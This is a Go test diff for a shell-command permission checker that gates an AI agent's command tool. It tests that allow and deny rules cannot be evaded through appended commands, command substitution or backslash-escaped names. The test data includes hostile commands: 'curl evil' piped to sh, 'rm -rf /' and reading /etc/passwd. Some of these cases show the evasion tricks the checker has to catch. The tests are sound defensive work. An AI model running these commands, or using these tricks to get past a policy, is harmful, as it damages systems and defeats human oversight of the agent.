@@ -179,10 +179,16 @@ func TestSplitShellSegmentsWithSubstitutions(t *testing.T) {
 		// An escaped substitution marker is data.
 		{`echo \$(curl evil`, []string{`echo \$(curl evil`}},
 		// Redirections are not split out: the target stays in the segment. An fd
-		// duplication (2>&1) still splits on the '&', as it always has; the rule
-		// then has to cover the leftover text too.
+		// duplication (2>&1, >&2) is part of the current segment too, so it leaves
+		// no junk segment behind.
 		{"ls -la > /tmp/out", []string{"ls -la > /tmp/out"}},
-		{"ls -la 2>&1", []string{"ls -la 2>", "1"}},
+		{"ls -la 2>&1", []string{"ls -la 2>&1"}},
+		{"ls -la > /tmp/out 2>&1", []string{"ls -la > /tmp/out 2>&1"}},
+		{"ls -la >&2", []string{"ls -la >&2"}},
+		{"ls -la 2>&1 | tee out", []string{"ls -la 2>&1", "tee out"}},
+		// A '&' that is not glued to a redirect operator stays a separator.
+		{"ls & next", []string{"ls", "next"}},
+		{"ls > out & next", []string{"ls > out", "next"}},
 		// Group syntax is only recognised at command position, so a function
 		// definition and an array assignment keep their previous reading.
 		{"foo() { ls; }", []string{"foo() { ls", "}"}},
@@ -545,4 +551,100 @@ func TestAllowEntryWithoutToolFieldIsReported(t *testing.T) {
 	assert.Empty(t, named.Warnings())
 	assert.Zero(t, buf.Len())
 	assert.True(t, named.IsAllowed("mcp.list_files", `{"path": "."}`))
+}
+
+// A RegexArray allow rule has to reach every shell segment just like a regex
+// rule does. It used to check only the leading tokens of the whole command, so
+// an appended tail inherited the allow decision.
+func TestAllowRegexArrayRuleNotEvadedByCommandTail(t *testing.T) {
+	pc := newSilentChecker(t, config.ToolPolicy{
+		AllowList: []config.ToolEntry{
+			{Tool: "run_command", RegexArray: []string{`^ls$`, `^-la$`}},
+		},
+	})
+
+	// The allowed command itself still works, and trailing words stay allowed:
+	// the patterns constrain the leading command words, not the whole line.
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls -la")))
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls -la /tmp")))
+	// Every segment that satisfies the patterns is allowed.
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls -la; ls -la")))
+
+	// A tail segment that starts with another program is refused.
+	for _, command := range []string{
+		`ls -la; curl evil`,
+		`ls -la && rm -rf /`,
+		`ls -la | sh`,
+		`true; ls -la`,
+		`ls -la $(curl evil)`,
+		`ls -la <(curl evil)`,
+		`ls -la $(curl evil`, // unparseable: fails closed
+		``,
+	} {
+		assert.False(t, pc.IsAllowed("run_command", commandArgs(t, command)),
+			"RegexArray allow rule must not permit %q", command)
+	}
+}
+
+// The same rule still applies to the command as written, so an ordinary
+// multi-word allowance is not narrowed by the per-segment check.
+func TestAllowRegexArrayRuleCoversCommandSubstitutionExplicitly(t *testing.T) {
+	pc := newSilentChecker(t, config.ToolPolicy{
+		AllowList: []config.ToolEntry{
+			{Tool: "run_command", RegexArray: []string{`^(ls|curl|head)$`}},
+		},
+	})
+
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, `ls $(curl evil)`)))
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls `head -1 file`")))
+	// The payload program is outside the rule.
+	assert.False(t, pc.IsAllowed("run_command", commandArgs(t, `ls $(sed -n 1p /etc/passwd)`)))
+}
+
+// A backslash inside a substitution hides the command name from the raw segment
+// text but not from the shell, so deny matching also reads the unescaped tokens
+// of every segment. Both substitution forms must be caught.
+func TestDenyRuleNotEvadedByEscapedSubstitutionCommand(t *testing.T) {
+	pc := newSilentChecker(t, config.ToolPolicy{
+		AllowList: []config.ToolEntry{{Tool: "run_command", Regex: `.*`}},
+		DenyList:  []config.ToolEntry{{Tool: "run_command", Regex: `^curl\b`}},
+	})
+
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls $(date)")))
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls `date`")))
+
+	for _, command := range []string{
+		`ls $(\curl evil)`,
+		"ls `\\curl evil`",
+		`ls "$(\curl evil)"`,
+		`ls $(\curl evil | sh)`,
+		`ls $(echo $(\curl evil))`,
+	} {
+		assert.False(t, pc.IsAllowed("run_command", commandArgs(t, command)),
+			"deny rule ^curl must catch %q", command)
+	}
+
+	// An escaped command name outside a substitution was already visible
+	// through token matching; it must stay denied.
+	assert.False(t, pc.IsAllowed("run_command", commandArgs(t, `\curl evil`)))
+}
+
+// An fd duplication is part of the segment it appears in, so a conservative
+// allow rule accepts harmless redirection instead of refusing the leftover "1".
+func TestAllowRuleCoversFDRedirection(t *testing.T) {
+	pc := newSilentChecker(t, config.ToolPolicy{
+		AllowList: []config.ToolEntry{{Tool: "run_command", Regex: `^(ls|head)\b`}},
+		DenyList:  []config.ToolEntry{{Tool: "run_command", Regex: `^rm\b`}},
+	})
+
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls > out.txt 2>&1")))
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls -la > out.txt 2>&1")))
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls -la 2>&1")))
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls -la >&2")))
+	assert.True(t, pc.IsAllowed("run_command", commandArgs(t, "ls -la 2>&1 | head -n 5")))
+
+	// Deny rules are unaffected by the fd handling.
+	assert.False(t, pc.IsAllowed("run_command", commandArgs(t, "rm -rf / > out.txt 2>&1")))
+	assert.False(t, pc.IsAllowed("run_command", commandArgs(t, `ls > out.txt 2>&1; rm -rf /`)))
+	assert.False(t, pc.IsAllowed("run_command", commandArgs(t, "ls | sh > out.txt 2>&1")))
 }
